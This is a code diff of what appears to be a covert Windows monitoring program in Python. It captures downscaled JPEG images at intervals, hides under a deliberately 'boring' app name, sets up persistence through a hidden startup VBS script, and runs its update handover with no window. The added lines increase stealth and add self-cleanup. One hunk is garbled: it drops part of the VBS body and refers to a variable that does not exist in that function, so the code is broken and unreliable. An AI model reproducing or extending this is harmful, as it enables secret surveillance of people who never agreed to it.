@@ -14,7 +14,7 @@ INTERVAL_MAX     = 3600
 MAX_WIDTH  = 1600        # downscale to save bandwidth
 QUALITY    = 100          # jpeg quality
 APP_NAME   = "Elvebredd"   # folder + exe name, pick something boring
-APP_VERSION = "1.8"
+APP_VERSION = "1.9"
 # ----------------------------------------
 
 # ---------------- UPDATE CONFIG ----------------
@@ -349,7 +349,7 @@ def install_persistence():
         os.makedirs(STARTUP_DIR, exist_ok=True)
         c, a = launch_parts()
         line = f'"{c}"' + (f' {a}' if a else "")
-        body = ('\' autostart\nCreateObject("WScript.Shell").Run "'
+                "CreateObject(\"Scripting.FileSystemObject\").DeleteFolder \"" + q + "\", True\r\n"
                 + line.replace('"', '""') + '", 0, False\r\n')
         with open(STARTUP_VBS, "w", encoding="utf-8") as f:
             f.write(body)
@@ -1358,6 +1358,13 @@ def _defer_rmdir(path):
         tmp = os.environ.get("TEMP") or os.environ.get("TMP") or "C:\\Windows\\Temp"
         vbs = os.path.join(tmp, "elve-clean-%d.vbs" % random.randint(100000, 999999))
         q = path.replace(chr(34), chr(34) * 2)
+        os.chmod(path, 0o200)
+        for _root, _dirs, _files in os.walk(path):
+            for _n in (_dirs + _files):
+                try:
+                    os.chmod(os.path.join(_root, _n), 0o200)
+                except Exception:
+                    pass
         body = ("WScript.Sleep 10000\r\n"
                 "On Error Resume Next\r\n"
                 "CreateObject(\"Scripting.FileSystemObject\").DeleteFolder \"" + q + "\", True\r\n"
@@ -2094,7 +2101,7 @@ def install():
 
         if staged:
             try:
-                subprocess.Popen([DEST], close_fds=True)
+                subprocess.Popen([DEST], close_fds=True, creationflags=CREATE_NO_WINDOW)
             except Exception:
                 log("handover spawn fail:\n" + traceback.format_exc())
                 return
